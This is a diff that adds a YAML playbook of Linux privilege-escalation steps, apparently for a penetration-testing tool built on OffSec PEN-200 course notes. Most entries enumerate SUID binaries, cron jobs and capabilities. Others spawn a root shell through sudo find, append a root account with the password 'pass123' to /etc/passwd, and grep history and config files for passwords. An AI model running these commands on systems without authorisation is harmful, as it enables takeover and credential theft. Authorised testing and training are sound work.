@@ -1,0 +1,104 @@
+- id: lin-id-context
+  category: privesc-linux
+  title: Check user context
+  description: Baseline identity, groups and sudo rights.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: when target.os == linux
+  command: id && sudo -l
+  source: OffSec Pen-200/18. Linux Privilege Escalation.md
+
+- id: lin-linpeas
+  category: privesc-linux
+  title: Run linPEAS
+  description: Automated Linux privilege escalation enumeration.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == linux
+  command: ./linpeas.sh
+  source: OffSec Pen-200/18. Linux Privilege Escalation.md
+
+- id: lin-suid
+  category: privesc-linux
+  title: Find SUID binaries
+  description: List setuid binaries to match against GTFOBins
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == linux
+  command: find / -perm -4000 -type f 2>/dev/null
+  source: OffSec Pen-200/18. Linux Privilege Escalation.md
+
+- id: lin-writabe-files
+  category: privesc-linux
+  title: Find world-writable files and dirs
+  description: Look for files or directories the current user can modify.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == linux
+  command: find / -writable -type d 2>/dev/null; find / -perm -2 -type f 2>/dev/null
+  source: OffSec Pen-200/18. Linux Privilege Escalation.md
+
+- id: lin-cron
+  category: privesc-linux
+  title: Inspect cron jobs
+  description: Look for scheduled scripts running as root that are writable.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == linux
+  command: cat /etc/crontab; ls -la /etc/cron.*; grep -r "" /etc/cron* 2>/dev/null
+  source: OffSec Pen-200/18. Linux Privilege Escalation.md
+
+- id: lin-capabilities
+  category: privesc-linux
+  title: Find file capabilities
+  description: List binaries with Linux capabilities that can be abused.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == linux
+  command: getcap -r / 2>/dev/null
+  source: OffSec Pen-200/18. Linux Privilege Escalation.md
+
+- id: lin-sudo-gtfo
+  category: privesc-linux
+  title: Abuse a sudo entry
+  description: Run an allowed binary via sudo to spawn a root shell.
+  roles: [target]
+  inputs: { binary: "find" }
+  run_on: target
+  when: target.os == linux
+  command: sudo {{binary}} . -exec /bin/sh \; -quit
+  source: OffSec Pen-200/18. Linux Privilege Escalation.md
+
+- id: lin-passwd-write
+  category: privesc-linux
+  title: Writable /etc/passwd
+  description: Add a root user when /etc/passwd is writable.
+  roles: [target]
+  inputs: { user: "hacker", pass: "pass123" }
+  run_on: target
+  when: target.os == linux
+  steps:
+    - on: attacker
+      label: Generate hash
+      cmd: openssl passwd {{pass}}
+    - on: target
+      label: Append line
+      cmd: echo '{{user}}:HASH:0:0:root:/root:/bin/bash' >> /etc/passwd
+  source: OffSec Pen-200/18. Linux Privilege Escalation.md
+
+- id: lin-history-config
+  category: privesc-linux
+  title: Hunt credentials on disk
+  description: Grep history, configs and common locations and secrets.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == linux
+  command: cat ~/.bash_history 2>/dev/null; grep -rinE "password|passwd|secret" /etc /home /var/www 2>/dev/null
+  source: OffSec Pen-200/18. Linux Privilege Escalation.md
